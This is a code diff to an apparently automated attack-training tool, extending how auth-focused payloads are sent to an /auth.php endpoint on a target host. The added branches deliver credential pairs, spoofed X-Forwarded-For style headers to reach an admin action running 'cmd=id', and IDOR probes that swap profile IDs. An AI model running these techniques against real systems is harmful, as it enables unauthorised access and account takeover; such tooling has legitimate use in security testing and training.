@@ -222,10 +222,23 @@ async def train_technique(technique, target, port, meta, distiller, progress, li
                         enc = urllib.parse.quote(b64)
                         url = f'{ep}?action=debug&data={enc}'
                     elif technique.specialist == 'auth' and ep == '/auth.php':
-                        # Auth endpoints need structured params
-                        if ':' in payload:
+                        # Auth endpoints need structured params per technique
+                        if ':' in payload and technique.id.startswith('auth.creds'):
                             user, pwd = payload.split(':', 1)
                             url = f'{ep}?action=default&user={urllib.parse.quote(user)}&pass={urllib.parse.quote(pwd)}'
+                        elif 'X-Forwarded-For' in payload or 'X-Original' in payload:
+                            # Header bypass — send as HTTP header
+                            hdr_parts = payload.split(': ', 1)
+                            if len(hdr_parts) == 2:
+                                st, body, _ = await _http_request(target, port,
+                                    f'{ep}?action=admin&cmd=id', timeout=5,
+                                    headers={hdr_parts[0]: hdr_parts[1]})
+                                url = f'{ep}?action=admin'  # For logging
+                            else:
+                                url = f'{ep}?action=admin&{param}={urllib.parse.quote(payload)}'
+                        elif payload.startswith('id=') or payload.startswith('user_id='):
+                            # IDOR — try profile endpoint with different IDs
+                            url = f'{ep}?action=profile&{payload}'
                         elif '=' in payload:
                             url = f'{ep}?action=admin&{payload}'
                         else:
